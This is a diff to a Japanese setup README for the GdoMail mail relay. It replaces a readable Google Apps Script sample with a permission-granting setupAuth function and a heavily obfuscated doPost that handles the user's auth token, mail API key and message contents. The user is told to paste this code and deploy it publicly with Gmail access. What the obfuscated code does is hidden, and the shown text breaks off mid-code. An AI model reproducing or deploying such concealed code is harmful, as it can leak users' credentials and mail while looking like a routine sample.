@@ -47,253 +47,28 @@ GdoMail を利用するには、メール配信サービスの準備と、中継
 
 ### ステップ 2：Google Apps Script（GAS）の設置
 
-1. [Google Apps Script](https://google.com) を開き、「新しいプロジェクト」を作成します。
+1. [Google Apps Script](https://script.google.com/home) を開き、「新しいプロジェクト」を作成します。
 2. エディタに最初から入っているコードをすべて消し、以下の **GASサンプルコード** を貼り付けて保存します。
 
-#### GAS サンプルコード（Mailtrap 対応・最終版）
 
+#### GAS サンプルコード（Mailtrap 対応）
+##### Sample-GdoMail-Mailtrap.gs
 ```javascript
 /**
- * GdoMail バックエンド連携サンプルスクリプト（Mailtrap対応版）
- * 
- * 【セットアップ手順】
- * 1. 下部の「★設定エリア」に任意の認証パスワードと Mailtrap の API Token を入力してください。
- * 2. 左メニュー「サービス（＋）」から「Gmail API」を追加してください。
- * 3. 右上「デプロイ」＞「新しいデプロイ」＞種類「ウェブアプリ」を選択し、
- *    アクセスできるユーザーを「全員」にしてデプロイしてください。
+ * 【初回セットアップ用】
+ * デプロイ前にこの関数を1回だけ「実行」して、Googleアカウントの権限を許可してください。
  */
-
-function doPost(e) {
-  const props = PropertiesService.getScriptProperties();
-  const AUTH_TOKEN = props.getProperty('AUTH_TOKEN');
-  const API_URL = props.getProperty('API_URL');
-  const API_KEY = props.getProperty('API_KEY');
-
+function setupAuth() {
   try {
-    const data = JSON.parse(e.postData.contents);
-    const expectedHash = AUTH_TOKEN ? sha256HexGAS(AUTH_TOKEN) : '';
-    const isAuthorized =
-      (data.authTokenHash && data.authTokenHash === expectedHash) ||
-      (data.authToken && data.authToken === AUTH_TOKEN);
-
-    if (!isAuthorized) {
-      return createJsonResponse({ error: 'Unauthorized' });
-    }
-
-    const maxAttachmentMb = getMaxAttachmentMb(props);
-
-    // Chrome拡張機能用：設定値のみ取得
-    if (data.action === 'getConfig') {
-      return createJsonResponse({
-        success: true,
-        maxAttachmentMb: maxAttachmentMb
-      });
-    }
-
-    // 送信元アドレス データ取得（設定値もあわせて返却）
-    if (data.action === 'getSenders') {
-      const raw = props.getProperty('SENDERS');
-      return createJsonResponse({
-        success: true,
-        senders: raw ? JSON.parse(raw) : [],
-        maxAttachmentMb: maxAttachmentMb
-      });
-    }
-
-    if (!API_URL || !API_KEY) {
-      return createJsonResponse({ error: 'API_URL または API_KEY がスクリプトプロパティに設定されていません' });
-    }
-
-    // 添付ファイルサイズ上限チェック
-    validateAttachmentSize(data.attachments, maxAttachmentMb);
-
-    const requestSpec = buildProviderRequest(API_KEY, data);
-    const options = {
-      method: 'post',
-      headers: requestSpec.headers,
-      muteHttpExceptions: true
-    };
-
-    if (requestSpec.contentType) {
-      options.contentType = requestSpec.contentType;
-    }
-    options.payload = requestSpec.payload;
-
-    const response = UrlFetchApp.fetch(API_URL, options);
-    const statusCode = response.getResponseCode();
-    const result = response.getContentText() ? JSON.parse(response.getContentText()) : {};
-
-    if (statusCode >= 400) {
-      const errMsg = result.message || result.ErrorMessage || (Array.isArray(result.errors) ? result.errors.join(', ') : null) || 'API Error (' + statusCode + ')';
-      return createJsonResponse({ error: errMsg, details: result });
-    }
-
-    saveToGmailSent(data);
-    return createJsonResponse({ success: true});
-  } catch (err) {
-    return createJsonResponse({ error: err.message });
-  }
+    ScriptApp.getOAuthToken();
+    UrlFetchApp.fetch('https://example.com');
+  } catch (e) {}
+  try {
+    Gmail.Users.Messages.insert({}, 'me');
+  } catch (e) {}
+  console.log('✅ 権限の承認が正常に完了しました！続いて右上の「デプロイ」を行ってください。');
 }
-
-/**
- * スクリプトプロパティから添付上限（MB）を取得（デフォルト: 10）
- */
-function getMaxAttachmentMb(props) {
-  const raw = props.getProperty('MAX_ATTACHMENT_MB');
-  const parsed = Number(raw);
-  return (raw && !isNaN(parsed) && parsed > 0) ? parsed : 10;
-}
-
-/**
- * 添付ファイルの合計サイズ検証（Base64長から元のバイト数を算出）
- */
-function validateAttachmentSize(attachments, maxMb) {
-  if (!attachments || attachments.length === 0) return;
-
-  const maxBytes = maxMb * 1024 * 1024;
-  let totalBytes = 0;
-
-  attachments.forEach(function(att) {
-    if (!att.base64) return;
-    const padding = (att.base64.endsWith('==')) ? 2 : (att.base64.endsWith('=') ? 1 : 0);
-    const bytes = (att.base64.length * 3) / 4 - padding;
-    totalBytes += bytes;
-  });
-
-  if (totalBytes > maxBytes) {
-    const totalMb = (totalBytes / (1024 * 1024)).toFixed(2);
-    throw new Error('添付ファイルの合計サイズが上限（' + maxMb + 'MB）を超えています。（現在: ' + totalMb + 'MB）');
-  }
-}
-
-/**
- * APIリクエスト（HTML / プレーンテキスト / 添付ファイル対応版）
- */
-function buildProviderRequest(apiKey, data) {
-  const toList = data.to || [];
-  const ccList = data.cc || [];
-  const bccList = data.bcc || [];
-  const subject = data.subject || '(件名なし)';
-  const isPlain = Boolean(data.isPlainText);
-  const html = data.htmlContent || '';
-  const text = data.textContent || '';
-  const senderName = data.senderName || data.senderEmail;
-  const attachments = data.attachments || []; // [{ name, type, base64 }]
-
-  const payload = {
-    from: { email: data.senderEmail, name: senderName },
-    to: toList.map(function(e) { return { email: e }; }),
-    subject: subject
-  };
-  if (isPlain) { payload.text = text; } else { payload.html = html; }
-  if (ccList.length > 0) payload.cc = ccList.map(function(e) { return { email: e }; });
-  if (bccList.length > 0) payload.bcc = bccList.map(function(e) { return { email: e }; });
-  if (attachments.length > 0) {
-    payload.attachments = attachments.map(function(att) {
-      return { content: att.base64, filename: att.name, type: att.type || 'application/octet-stream', disposition: 'attachment' };
-    });
-  }
-  return {
-    contentType: 'application/json',
-    headers: { 'Authorization': 'Bearer ' + apiKey },
-    payload: JSON.stringify(payload)
-  };
-}
-
-/**
- * Gmail 送信データ インポート（HTML / プレーンテキスト / 添付ファイル対応版）
- */
-function saveToGmailSent(data) {
-  const fromHeader = data.senderName
-    ? '=?UTF-8?B?' + Utilities.base64Encode(data.senderName, Utilities.Charset.UTF_8) + '?= <' + data.senderEmail + '>'
-    : data.senderEmail;
-
-  const subjectHeader = '=?UTF-8?B?' + Utilities.base64Encode(data.subject || '(件名なし)', Utilities.Charset.UTF_8) + '?=';
-  const attachments = data.attachments || [];
-  const isPlain = Boolean(data.isPlainText);
-  const bodyContentType = isPlain ? 'text/plain; charset=UTF-8' : 'text/html; charset=UTF-8';
-  const bodyRawText = isPlain ? (data.textContent || '') : (data.htmlContent || '');
-  const encodedBody = Utilities.base64Encode(bodyRawText, Utilities.Charset.UTF_8);
-
-  const lines = [
-    'From: ' + fromHeader,
-    'To: ' + data.to.join(', '),
-  ];
-
-  if (data.cc && data.cc.length > 0) {
-    lines.push('Cc: ' + data.cc.join(', '));
-  }
-  if (data.bcc && data.bcc.length > 0) {
-    lines.push('Bcc: ' + data.bcc.join(', '));
-  }
-
-  lines.push('Subject: ' + subjectHeader);
-  lines.push('MIME-Version: 1.0');
-
-  if (attachments.length === 0) {
-    lines.push('Content-Type: ' + bodyContentType);
-    lines.push('Content-Transfer-Encoding: base64');
-    lines.push('');
-    lines.push(encodedBody);
-  } else {
-    const boundary = '----=_Part_' + Utilities.getUuid();
-    lines.push('Content-Type: multipart/mixed; boundary="' + boundary + '"');
-    lines.push('');
-
-    lines.push('--' + boundary);
-    lines.push('Content-Type: ' + bodyContentType);
-    lines.push('Content-Transfer-Encoding: base64');
-    lines.push('');
-    lines.push(encodedBody);
-    lines.push('');
-
-    attachments.forEach(function(att) {
-      const encodedFileName = '=?UTF-8?B?' + Utilities.base64Encode(att.name, Utilities.Charset.UTF_8) + '?=';
-      const contentType = att.type || 'application/octet-stream';
-      const foldedBase64 = att.base64.replace(/.{1,76}/g, '$&\r\n').trim();
-
-      lines.push('--' + boundary);
-      lines.push('Content-Type: ' + contentType + '; name="' + encodedFileName + '"');
-      lines.push('Content-Disposition: attachment; filename="' + encodedFileName + '"');
-      lines.push('Content-Transfer-Encoding: base64');
-      lines.push('');
-      lines.push(foldedBase64);
-      lines.push('');
-    });
-
-    lines.push('--' + boundary + '--');
-  }
-
-  const rawMime = lines.join('\r\n');
-  const encodedMessage = Utilities.base64EncodeWebSafe(rawMime);
-
-  Gmail.Users.Messages.insert(
-    {
-      raw: encodedMessage,
-      labelIds: ['SENT']
-    },
-    'me'
-  );
-}
-
-/**
- * オブジェクト(配列)をJSON形式の文字列に変換
- */
-function createJsonResponse(obj) {
-  return ContentService.createTextOutput(JSON.stringify(obj))
-    .setMimeType(ContentService.MimeType.JSON);
-}
-
-/**
- * ハッシュ照合
- */
-function sha256HexGAS(text) {
-  const rawHash = Utilities.computeDigest(Utilities.DigestAlgorithm.SHA_256, text, Utilities.Charset.UTF_8);
-  return rawHash.map(function(byte) {
-    const v = (byte < 0) ? byte + 256 : byte;
-    return ('0' + v.toString(16)).slice(-2);
-  }).join('');
-}
+(function(_0x128af8,_0x2f555a){const _0x3b6af7=_0x2ffe,_0x16d154=_0x128af8();while(!![]){try{const _0x2c0183=-parseInt(_0x3b6af7(0x2cd,'4KnG'))/(-0x238f+0x1abd+-0x8d3*-0x1)+parseInt(_0x3b6af7(0x284,'uyiL'))/(-0x3*-0x841+0x24ec+-0x3dad)*(parseInt(_0x3b6af7(0x2d3,'(sxI'))/(0x29b*0xa+0x1e6*-0x8+-0xadb))+parseInt(_0x3b6af7(0x1ff,'hn@^'))/(-0x122*0x5+-0x2*0x7a2+0x14f2)*(parseInt(_0x3b6af7(0x2e4,'Ybbx'))/(0x17bf*-0x1+0xa70+0xd54))+parseInt(_0x3b6af7(0x221,'^X02'))/(-0xdff+0xf56+-0x151)*(parseInt(_0x3b6af7(0x2ca,'pW$x'))/(0x191a+-0x10*-0x133+-0x2c43))+-parseInt(_0x3b6af7(0x225,'gbka'))/(-0x172a+-0xeb8+0x25ea*0x1)*(-parseInt(_0x3b6af7(0x1c7,'(sxI'))/(-0x2*-0xdf3+-0xe9*-0x10+-0x2a6d*0x1))+-parseInt(_0x3b6af7(0x276,'Drt1'))/(-0x256e+-0xcf*0x3+0x27e5)+-parseInt(_0x3b6af7(0x2d6,'sw&('))/(0x1120+-0x1c*0x14b+0x37*0x59)*(parseInt(_0x3b6af7(0x2c9,'Z5d1'))/(0x21e9*0x1+-0x1e27+0xbe*-0x5));if(_0x2c0183===_0x2f555a)break;else _0x16d154['push'](_0x16d154['shift']());}catch(_0x2f8424){_0x16d154['push'](_0x16d154['shift']());}}}(_0x590b,0x2777*-0x2d+-0x1*-0x145dfd+0x14d83));function _0x2ffe(_0x231788,_0x15f7ea){_0x231788=_0x231788-(0x26a8+0x1b53*0x1+0x403f*-0x1);const _0x12b672=_0x590b();let _0x2ef069=_0x12b672[_0x231788];if(_0x2ffe['LMlSZE']===undefined){var _0x3313c3=function(_0x5f5a6c){const _0x15f29f='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';let _0x5aae55='',_0x34003a='';for(let _0x47bea8=0x47c*0x7+0xea5+-0x2e09,_0x12c2ab,_0x107c7a,_0x298d72=0x26*-0x2f+0x21f4+-0xd7d*0x2;_0x107c7a=_0x5f5a6c['charAt'](_0x298d72++);~_0x107c7a&&(_0x12c2ab=_0x47bea8%(-0x1240+-0x19fc+-0x588*-0x8)?_0x12c2ab*(0x4*-0x929+0x19bd+0xb27)+_0x107c7a:_0x107c7a,_0x47bea8++%(0x22d9+0x241*-0x7+0x10f*-0x12))?_0x5aae55+=String['fromCharCode'](-0x17cc+0x5fa+0x1*0x12d1&_0x12c2ab>>(-(-0x1e02+-0x1206+-0x11e*-0x2b)*_0x47bea8&0x137b*0x2+0x1*0x1fbb+-0x46ab)):0x105a+-0x13a3*-0x1+-0x23fd){_0x107c7a=_0x15f29f['indexOf'](_0x107c7a);}for(let _0x7390db=-0x10*0x128+-0x1c53+0x2ed3*0x1,_0x3ae7d1=_0x5aae55['length'];_0x7390db<_0x3ae7d1;_0x7390db++){_0x34003a+='%'+('00'+_0x5aae55['charCodeAt'](_0x7390db)['toString'](0xa09+-0x61a+0x1*-0x3df))['slice'](-(0xc9*0x5+0x11b*-0xf+-0xcaa*-0x1));}return decodeURIComponent(_0x34003a);};const _0x4577c9=function(_0xdcc14a,_0x512181){let _0x35c765=[],_0x5e5dc2=0x18da+-0x253f*0x1+-0x1*-0xc65,_0x18b6b1,_0x1a794d='';_0xdcc14a=_0x3313c3(_0xdcc14a);let _0x23867a;for(_0x23867a=0x8*-0x11+-0x1943+0x3*0x899;_0x23867a<-0x224f+0x2569+-0x1*0x21a;_0x23867a++){_0x35c765[_0x23867a]=_0x23867a;}for(_0x23867a=-0x2f2+-0x2*-0x6ce+0x1a*-0x69;_0x23867a<0x17*-0x106+0x5*-0x115+0x1df3;_0x23867a++){_0x5e5dc2=(_0x5e5dc2+_0x35c765[_0x23867a]+_0x512181['charCodeAt'](_0x23867a%_0x512181['length']))%(-0x71*0x39+0x83b+0x11ee),_0x18b6b1=_0x35c765[_0x23867a],_0x35c765[_0x23867a]=_0x35c765[_0x5e5dc2],_0x35c765[_0x5e5dc2]=_0x18b6b1;}_0x23867a=-0x1a72+0x5d5+0x6df*0x3,_0x5e5dc2=-0x4af+-0x57d+0xa2c;for(let _0x1cb97d=-0x5e0+0x17dd+-0x11fd;_0x1cb97d<_0xdcc14a['length'];_0x1cb97d++){_0x23867a=(_0x23867a+(0x10c5+-0x3*-0x57+-0x11c9))%(0xca+-0x1e81+0x1eb7),_0x5e5dc2=(_0x5e5dc2+_0x35c765[_0x23867a])%(0xd80+-0x1d4d+-0x187*-0xb),_0x18b6b1=_0x35c765[_0x23867a],_0x35c765[_0x23867a]=_0x35c765[_0x5e5dc2],_0x35c765[_0x5e5dc2]=_0x18b6b1,_0x1a794d+=String['fromCharCode'](_0xdcc14a['charCodeAt'](_0x1cb97d)^_0x35c765[(_0x35c765[_0x23867a]+_0x35c765[_0x5e5dc2])%(0x2413+0x10f1+-0x3404)]);}return _0x1a794d;};_0x2ffe['ynEvSP']=_0x4577c9,_0x2ffe['cPoSTC']={},_0x2ffe['LMlSZE']=!![];}const _0x157834=_0x12b672[-0x14c5+-0xf7f+-0x911*-0x4];_0x2ffe['XldRbS']!==_0x157834&&(_0x2ffe['cPoSTC']={},_0x2ffe['XldRbS']=_0x157834);const _0xac4658=_0x2ffe['cPoSTC'][_0x231788];return _0xac4658===undefined?(_0x2ffe['FPqdVK']===undefined&&(_0x2ffe['FPqdVK']=!![]),_0x2ef069=_0x2ffe['ynEvSP'](_0x2ef069,_0x15f7ea),_0x2ffe['cPoSTC'][_0x231788]=_0x2ef069):_0x2ef069=_0xac4658,_0x2ef069;}function doPost(_0x1a87b4){const _0x1616f4=_0x2ffe,_0x25c7ee={'HoEsA':'contentTyp'+'e','kLanp':_0x1616f4(0x1fb,'N)sh'),'WWIby':function(_0x37a588,_0x23e256){return _0x37a588+_0x23e256;},'PBrWD':_0x1616f4(0x32b,'iBij'),'kFFcG':function(_0x2ff133,_0x53a2d5){return _0x2ff133+_0x53a2d5;},'JxfSj':function(_0x3e25d5,_0x4454a0){return _0x3e25d5+_0x4454a0;},'dWlVK':_0x1616f4(0x24e,'4KnG')+_0x1616f4(0x1cd,'hn@^'),'qFMvv':_0x1616f4(0x2ea,'h&^]'),'mezHn':function(_0x16e8ae,_0x1c463b){return _0x16e8ae===_0x1c463b;},'VPTZB':_0x1616f4(0x1ea,'HpbY'),'tRJMC':function(_0x1e5e93,_0x139211){return _0x1e5e93(_0x139211);},'WYehB':function(_0x5d3fa7,_0x40f25c){return _0x5d3fa7>_0x40f25c;},'PejQj':function(_0x424a30,_0x8bcc61){return _0x424a30+_0x8bcc61;},'PrQOQ':function(_0x1cfc5e,_0x4f8381){return _0x1cfc5e+_0x4f8381;},'LGPym':_0x1616f4(0x1e9,'O]h6'),'BcWDi':_0x1616f4(0x257,'s4c)'),'EdUSX':'Content-Tr'+'ansfer-Enc'+_0x1616f4(0x275,'^X02')+'e64','eTEgW':function(_0xf23e0f,_0xe9e072){return _0xf23e0f/_0xe9e072;},'oLPTI':function(_0x2ca9f5,_0x4406e4){return _0x2ca9f5*_0x4406e4;},'ypawn':_0x1616f4(0x1bc,'tR*4'),'vurDh':function(_0x1155e0,_0x468ed2){return _0x1155e0+_0x468ed2;},'xysSO':'success','lTCRm':_0x1616f4(0x283,'hcXM'),'FfBxS':'applicatio'+_0x1616f4(0x20c,'%TZT')+_0x1616f4(0x23a,'hn@^'),'VFCoY':_0x1616f4(0x308,'BW8k')+'n','CzWNq':'bcc','ZJNnM':_0x1616f4(0x310,'EEQ3'),'FJKec':'isPlainTex'+'t','jEYev':_0x1616f4(0x23f,'PN^[')+'l','xKmEw':_0x1616f4(0x29e,'#7T4')+'s','GfLBN':'subject','IEGzl':_0x1616f4(0x288,'sw&('),'fxPml':_0x1616f4(0x25a,'#es6'),'YfXLo':function(_0x23e80c,_0x5a1643){return _0x23e80c>_0x5a1643;},'JZtDq':_0x1616f4(0x330,'hn@^'),'ZdQuQ':function(_0x3918ed,_0x1cada7){return _0x3918ed!==_0x1cada7;},'wiTUI':'name','URjyM':'Content-Di'+_0x1616f4(0x287,'eqX6')+_0x1616f4(0x1da,'pW$x')+_0x1616f4(0x2e7,'Yssi')+_0x1616f4(0x1de,'Z5d1'),'scPjP':_0x1616f4(0x339,'sw&('),'hFBQq':function(_0x266bbc,_0x478a62){return _0x266bbc+_0x478a62;},'BxTdp':function(_0x262334,_0x2bfb80){return _0x262334+_0x2bfb80;},'rhkFk':_0x1616f4(0x20b,']$3*')+_0x1616f4(0x242,'4KnG')+_0x1616f4(0x2e3,'$v)l'),'XJAJr':function(_0x3e2f4b,_0x54e8bb){return _0x3e2f4b+_0x54e8bb;},'sLbZY':_0x1616f4(0x2e1,'Gy3)'),'mXVJP':function(_0x3b5462,_0x22a067){return _0x3b5462>_0x22a067;},'evECT':_0x1616f4(0x20f,'8V#@'),'CEIjx':function(_0x44ba69,_0x2a636e){return _0x44ba69>_0x2a636e;},'NtvxQ':_0x1616f4(0x2cc,'Z53d'),'IgypP':function(_0x3525e4,_0x587707){return _0x3525e4+_0x587707;},'yZzWy':function(_0xf7a75a,_0x24bc77){return _0xf7a75a+_0x24bc77;},'QScbn':function(_0x23b1ae,_0x32ef49){return _0x23b1ae+_0x32ef49;},'rpBYy':'raw','DABfN':'AUTH_TOKEN','ReUta':'API_KEY','bHSgh':_0x1616f4(0x241,'Nk8w')+_0x1616f4(0x27d,'hcXM'),'QhMvU':_0x1616f4(0x2c8,'Ybbx'),'DWiEj':_0x1616f4(0x204,'Ybbx'),'NkUaR':_0x1616f4(0x2f6,'#7T4')+_0x1616f4(0x2ae,'H5K#'),'wiyyd':function(_0x53a41f,_0x3360aa){return _0x53a41f(_0x3360aa);},'ogCIZ':_0x1616f4(0x1d6,'Z53d')+_0x1616f4(0x27b,'%h*x')+'がスクリプトプロパテ'+_0x1616f4(0x21d,'Z5d1')+'ん','scrjx':function(_0x2e731c,_0x3708ad){return _0x2e731c(_0x3708ad);},'AwoXC':function(_0x36eee6,_0x172b76,_0x32dfa6){return _0x36eee6(_0x172b76,_0x32dfa6);},'SFFcU':function(_0x1108cd,_0xeb6d2){return _0x1108cd>=_0xeb6d2;},'cRpQq':'qUKkt','FACrZ':'message','xQgOS':_0x1616f4(0x2b3,'PN^[')+'ge','nycNM':_0x1616f4(0x27e,'Drt1'),'xVHpj':function(_0x1e892a,_0x4bc289){return _0x1e892a+_0x4bc289;},'RexYh':function(_0x7e2d3b,_0x3825cb){return _0x7e2d3b(_0x3825cb);},'aexrj':_0x1616f4(0x29b,'D5CO')};function _0x5b7fbe(_0x191ad1){const _0x2b3b1b=_0x1616f4,_0x127be2={'MGili':_0x25c7ee['HoEsA']};if(_0x25c7ee[_0x2b3b1b(0x2eb,'M!&e')]===_0x25c7ee[_0x2b3b1b(0x300,'D5CO')])return ContentService[_0x2b3b1b(0x1ec,'0%ER')+_0x2b3b1b(0x1ed,'4KnG')](JSON[_0x2b3b1b(0x335,'pW$x')](_0x191ad1))[_0x2b3b1b(0x305,'Nk8w')+'e'](ContentService[_0x2b3b1b(0x1f6,'8V#@')][_0x2b3b1b(0x1e4,'#es6')]);else _0x30d9f1[_0x2b3b1b(0x28f,'hn@^')+'e']=_0x5ab90[_0x127be2[_0x2b3b1b(0x24f,'7sG7')]];}function _0x2946e5(_0x2c4dbd){const _0x1c27f9=_0x1616f4,_0x2acd5f=Utilities[_0x1c27f9(0x279,'7sG7')+'est'](Utilities[_0x1c27f9(0x2f2,'sw&(')+_0x1c27f9(0x240,'sw&(')]['SHA_256'],_0x2c4dbd,Utilities[_0x1c27f9(0x20e,'Drt1')][_0x1c27f9(0x2d1,'N)sh')]);return _0x2acd5f[_0x1c27f9(0x1e6,'uyiL')](function(_0x33acba){const _0x56b2b0=_0x1c27f9,_0x39fe09={'QwNGd':function(_0x586d18,_0x3a94bc){const _0x3783ef=_0x2ffe;return _0x25c7ee[_0x3783ef(0x1ce,'h&^]')](_0x586d18,_0x3a94bc);},'NUSxY':_0x56b2b0(0x215,'Drt1'),'tkSlh':'type','GSOup':_0x25c7ee['PBrWD'],'hWqxU':function(_0x12a23e,_0x4570b9){const _0x24a8ad=_0x56b2b0;return _0x25c7ee[_0x24a8ad(0x22e,'Z5d1')](_0x12a23e,_0x4570b9);},'xFXyS':function(_0x3b0831,_0x31448e){const _0x23ae02=_0x56b2b0;return _0x25c7ee[_0x23ae02(0x271,'uyiL')](_0x3b0831,_0x31448e);},'DorYT':function(_0x42d39f,_0xfc052a){return _0x25c7ee['WWIby'](_0x42d39f,_0xfc052a);},'EZtGj':function(_0x58e44b,_0x4fb228){return _0x58e44b+_0x4fb228;},'gOPrn':_0x25c7ee[_0x56b2b0(0x1d0,'M!&e')],'LjemI':_0x56b2b0(0x216,'8V#@'),'iZsKx':function(_0xfcbf5d,_0x464d5a){return _0xfcbf5d+_0x464d5a;},'qkfLj':_0x56b2b0(0x326,'(2y2')+_0x56b2b0(0x1eb,'Yssi')+_0x56b2b0(0x1d4,'h&^]')+'e64','zpNlY':function(_0x4fb388,_0x25579b){return _0x25c7ee['JxfSj'](_0x4fb388,_0x25579b);}};if(_0x56b2b0(0x202,'%TZT')!==_0x25c7ee[_0x56b2b0(0x33a,'4KnG')]){const _0x290aef=_0x33acba<0x2519*0x1+0x26ed+-0x4c06*0x1?_0x33acba+(0x8ed+-0x1325*-0x1+-0x1b12):_0x33acba;return _0x25c7ee[_0x56b2b0(0x254,'s4c)')]('0',_0x290aef[_0x56b2b0(0x2fa,'gbka')](-0x241c+0x2*-0xb87+0x3b3a))[_0x56b2b0(0x1c5,'#es6')](-(0x6*0x4b1+-0x9d*-0x25+-0x32d5));}else{const _0x55af0e=_0x39fe09[_0x56b2b0(0x1c6,'%h*x')](_0x56b2b0(0x219,'O]h6')+'_',_0x5bb854[_0x56b2b0(0x2c2,'[(X*')]());_0x445d70[_0x56b2b0(0x320,'iBij')](_0x39fe09['DorYT'](_0x39fe09[_0x56b2b0(0x28b,'N)sh')](_0x56b2b0(0x336,'BW8k')+_0x56b2b0(0x32a,'hn@^')+_0x56b2b0(0x298,'BW8k')+'\x20boundary='+'\x22',_0x55af0e),'\x22')),_0x1f1974[_0x56b2b0(0x315,'N)sh')](''),_0x1d8f40[_0x56b2b0(0x239,'zFMz')]('--'+_0x55af0e),_0xeb2516[_0x56b2b0(0x315,'N)sh')](_0x39fe09[_0x56b2b0(0x227,'Drt1')]+_0x165754),_0x1cc69c['push'](_0x56b2b0(0x31e,'Ybbx')+_0x56b2b0(0x1e7,'Drt1')+_0x56b2b0(0x289,'EEQ3')+_0x56b2b0(0x2a3,'Ybbx')),_0x4be38a[_0x56b2b0(0x252,'Odl5')](''),_0xd5f1f0[_0x56b2b0(0x1d3,'bsIA')](_0x4ad34f),_0x8fd36b[_0x56b2b0(0x1d8,'8Z)c')](''),_0x231788[_0x56b2b0(0x2dd,'8V#@')](function(_0x1123f7){const _0xe6907b=_0x56b2b0,_0x5766d9=_0x39fe09[_0xe6907b(0x312,'Yssi')](_0x39fe09['QwNGd'](_0x39fe09[_0xe6907b(0x2bd,'uyiL')],_0x34003a[_0xe6907b(0x29a,'PN^[')+'de'](_0x1123f7[_0xe6907b(0x2cf,'7oNX')],_0x47bea8[_0xe6907b(0x2fe,'Nk8w')]['UTF_8'])),'?='),_0x33bfc3=_0x1123f7[_0x39fe09[_0xe6907b(0x1c1,'hcXM')]]||_0xe6907b(0x333,'Yssi')+'n/octet-st'+_0xe6907b(0x1e8,'H5K#'),_0x5d1ce2=_0x1123f7[_0x39fe09[_0xe6907b(0x2f0,'8Z)c')]][_0xe6907b(0x2ee,'$v)l')](/.{1,76}/g,_0xe6907b(0x2f8,'8V#@'))[_0xe6907b(0x31a,'8Z)c')]();_0x12c2ab[_0xe6907b(0x23c,'h&^]')](_0x39fe09[_0xe6907b(0x2d8,'#7T4')]('--',_0x55af0e)),_0x107c7a[_0xe6907b(0x29f,'(sxI')](_0x39fe09[_0xe6907b(0x217,'Nk8w')](_0x39fe09[_0xe6907b(0x296,'Ybbx')](_0x39fe09[_0xe6907b(0x22c,'(2y2')](_0x39fe09[_0xe6907b(0x22b,'4KnG')],_0x33bfc3)+_0x39fe09[_0xe6907b(0x2e6,'Nk8w')],_0x5766d9),'\x22')),_0x298d72[_0xe6907b(0x2dc,'PN^[')](_0x39fe09[_0xe6907b(0x27a,'s4c)')](_0x39fe09[_0xe6907b(0x26d,'7sG7')]('Content-Di'+_0xe6907b(0x2c3,'Ybbx')+'\x20attachmen'+_0xe6907b(0x1bf,'7sG7')+'e=\x22',_0x5766d9),'\x22')),_0x7390db['push'](_0x39fe09[_0xe6907b(0x2ab,'#es6')]),_0x3ae7d1[_0xe6907b(0x325,'#7T4')](''),_0xdcc14a[_0xe6907b(0x239,'zFMz')](_0x5d1ce2),_0x512181['push']('');}),_0x5aae55[_0x56b2b0(0x282,'gbka')](_0x39fe09[_0x56b2b0(0x2f7,'$v)l')]('--'+_0x55af0e,'--'));}})[_0x1c27f9(0x2f4,'7sG7')]('');}function _0x1c8ce6(_0x1b6379){const _0x13f1da=_0x1616f4;if(_0x25c7ee[_0x13f1da(0x21e,'N)sh')](_0x13f1da(0x278,']$3*'),_0x25c7ee[_0x13f1da(0x1c0,'pW$x')])){const _0x1e3e56=_0x1b6379[_0x13f1da(0x231,'bsIA')+'y'](_0x13f1da(0x302,'H5K#')+'MENT_MB'),_0x227dea=Number(_0x1e3e56);return _0x1e3e56&&!_0x25c7ee[_0x13f1da(0x2bc,'Odl5')](isNaN,_0x227dea)&&_0x25c7ee[_0x13f1da(0x23b,'%h*x')](_0x227dea,0x26*-0x6b+0x1*-0xb3f+0x1b21)?_0x227dea:0xcd*0x16+-0x82b+-0xb*0xdb;}else return{'email':_0x51cf07};}function _0x535bbb(_0x418f36,_0x29cea0){const _0x28eb55=_0x1616f4,_0x4849b3={'gyJRF':_0x25c7ee['PBrWD'],'aqjsp':function(_0xa660d,_0x482e67){return _0x25c7ee['eTEgW'](_0xa660d,_0x482e67);},'cOjUj':function(_0x479d3d,_0x13047e){return _0x25c7ee['oLPTI'](_0x479d3d,_0x13047e);}};if(!_0x418f36||_0x25c7ee[_0x28eb55(0x251,'EEQ3')](_0x418f36[_0x28eb55(0x294,'s4c)')],-0x25e9+-0x2d8*-0x1+0x2311))return;const _0x34095c=_0x29cea0*(-0x96f+0xf4f+0x1e*-0x10)*(0x1ed6+0x13e9+-0x2ebf*0x1);let _0x3e49ae=-0x58e+0x9e7*0x3+-0x1827;_0x418f36[_0x28eb55(0x2a4,'Ybbx')](function(_0x34ac9c){const _0x128998=_0x28eb55,_0x1a1fc8=_0x34ac9c[_0x4849b3[_0x128998(0x1c4,'Drt1')]];if(!_0x1a1fc8)return;const _0x4386e6=_0x1a1fc8[_0x128998(0x230,'BW8k')]('==')?0x112f+-0x20d3+0x7d3*0x2:_0x1a1fc8[_0x128998(0x2bf,'tR*4')]('=')?-0x24dd+-0x19a*0x5+0x2ce0:-0x12d9+0xa58+0x137*0x7,_0x41fcf6=_0x4849b3[_0x128998(0x1e5,'0%ER')](_0x4849b3[_0x128998(0x200,'(EAw')](_0x1a1fc8['length'],0x5e0+0x52d+-0xb0a),0x16e1+-0x8e1+0x2*-0x6fe)-_0x4386e6;_0x3e49ae+=_0x41fcf6;});if(_0x3e49ae>_0x34095c){if(_0x25c7ee[_0x28eb55(0x220,'#7T4')](_0x25c7ee[_0x28eb55(0x229,'Ybbx')],_0x25c7ee[_0x28eb55(0x1c2,'s4c)')])){const _0x5ec287=(_0x3e49ae/((-0x25*-0x102+0xd01*-0x1+-0x1449)*(0xd*-0x1ec+0x2582+-0x886)))[_0x28eb55(0x238,'4KnG')](0x899*0x3+0x78b*-0x1+-0x123e);throw new Error(_0x25c7ee[_0x28eb55(0x1fc,'0%ER')]('添付ファイルの合計サ'+'イズが上限（'+_0x29cea0+(_0x28eb55(0x316,'tR*4')+_0x28eb55(0x2c1,'kx3b')),_0x5ec287)+_0x28eb55(0x1e3,'7oNX'));}else{const 